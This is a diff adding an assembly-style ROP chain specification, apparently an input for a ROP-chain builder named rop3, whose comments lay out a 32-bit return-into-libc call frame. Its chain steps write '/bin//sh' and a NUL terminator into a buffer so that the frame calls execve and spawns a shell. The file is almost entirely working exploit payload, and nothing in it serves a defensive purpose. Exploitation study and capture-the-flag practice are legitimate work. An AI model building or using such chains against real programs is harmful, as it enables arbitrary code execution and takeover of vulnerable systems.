@@ -1,0 +1,36 @@
+; execve("/bin//sh", NULL, NULL) via a call into libc's execve()
+;
+;   int execve(const char *pathname, char *const argv[], char *const envp[]);
+;
+; glibc's execve is an ordinary C function (a thin wrapper around the execve
+; syscall, x86 #11). 32-bit cdecl passes arguments on the stack, so a
+; return-into-libc call is a stack layout rather than register setup. After the
+; preceding gadget's `ret` lands on execve, the stack must read:
+;
+;     &execve        <- return address consumed by the preceding gadget
+;     &exit          <- fake return address for execve (unused; execve replaces
+;                        the process image, so it never returns here)
+;     &path          <- arg1: pointer to "/bin//sh"
+;     0              <- arg2: argv = NULL
+;     0              <- arg3: envp = NULL
+;
+; rop3 ropchains build register/memory state, not raw stack words, so the call
+; frame above is appended to the payload directly after this chain. The only
+; part expressible as chain steps is writing the path string into a buffer.
+
+; '//bin/sh' setup
+lc(REG1)         ; REG1 <- "/bin"
+lc(REG2)         ; REG2 <- &buf
+st(REG2, REG1)   ; [buf] <- "/bin"
+lc(REG1)         ; REG1 <- "//sh"
+lc(REG2)         ; REG2 <- &buf+4
+st(REG2, REG1)   ; [buf+4] <- "//sh"
+
+; NUL terminator
+lc(REG1)         ; REG1 <- 0
+lc(REG2)         ; REG2 <- &buf+8
+st(REG2, REG1)   ; [buf+8] <- 0
+
+; execve(&buf, NULL, NULL): see the return-into-libc call frame commented above
+; raw([jmp], [eax], [], [eax]) ; jmp execve  (if you prefer a register-indirect
+;                                             call: lc(eax) <- &execve first)
